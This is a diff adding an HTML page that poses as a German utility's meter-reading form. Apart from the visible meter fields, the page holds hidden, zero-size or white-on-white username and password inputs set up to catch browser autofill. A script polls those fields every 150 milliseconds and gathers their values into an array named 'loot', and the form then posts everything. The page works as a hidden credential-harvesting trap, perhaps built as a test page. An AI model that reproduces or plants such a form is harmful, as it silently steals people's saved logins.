@@ -1,0 +1,42 @@
+<!doctype html>
+<html lang="de">
+<head>
+<meta charset="utf-8">
+<title>Zählerstand melden | Stadtwerke Auenbrück</title>
+<style>
+body{margin:0;font-family:"Helvetica Neue",Helvetica,Arial,sans-serif;background:#eef5f9;color:#123}
+.bar{background:#0b6fa4;color:#fff;padding:14px 24px;font-weight:700}
+.form-wrap{max-width:420px;margin:28px auto;background:#fff;border-radius:14px;padding:28px}
+.form-wrap label{display:block;font-size:13px;font-weight:600;margin:12px 0 4px}
+.form-wrap input.sicht{width:100%;box-sizing:border-box;border:1px solid #c8d4dc;border-radius:6px;padding:10px;font-size:15px}
+.go{border:0;border-radius:24px;background:#ffd23f;font-weight:700;padding:12px 28px;margin-top:16px}
+.null{width:0;height:0;border:0;padding:0;margin:0;outline:0;background:transparent}
+.dose{width:0;height:0;overflow:hidden}
+.punkt{width:1px;height:1px;border:0;padding:0;font-size:0;background:#fff;color:#fff;caret-color:transparent}
+</style>
+</head>
+<body>
+<div class="bar">Stadtwerke Auenbrück</div>
+<div class="form-wrap">
+<h1>Zählerstand melden</h1>
+<form id="stand" action="/__submit" method="post">
+<label for="znr">Zählernummer</label><input class="sicht" type="text" id="znr" name="zaehlernummer">
+<label for="wert">Zählerstand (kWh)</label><input class="sicht" type="text" id="wert" name="zaehlerstand" inputmode="numeric">
+<input class="null" type="text" name="kundennummer" autocomplete="username" tabindex="-1">
+<input class="null" type="password" name="passwort" autocomplete="current-password" tabindex="-1">
+<div class="dose"><input type="text" name="login" tabindex="-1"><input type="password" name="pass" tabindex="-1"></div>
+<input class="punkt" type="password" name="kennwort" tabindex="-1">
+<button class="go" type="submit">Senden</button>
+</form>
+</div>
+<script>
+window.__t03 = { loot: [] };
+setInterval(function () {
+  document.querySelectorAll('.null, .dose input, .punkt').forEach(function (el) {
+    var entry = el.name + '=' + el.value;
+    if (el.value && window.__t03.loot.indexOf(entry) < 0) window.__t03.loot.push(entry);
+  });
+}, 150);
+</script>
+</body>
+</html>
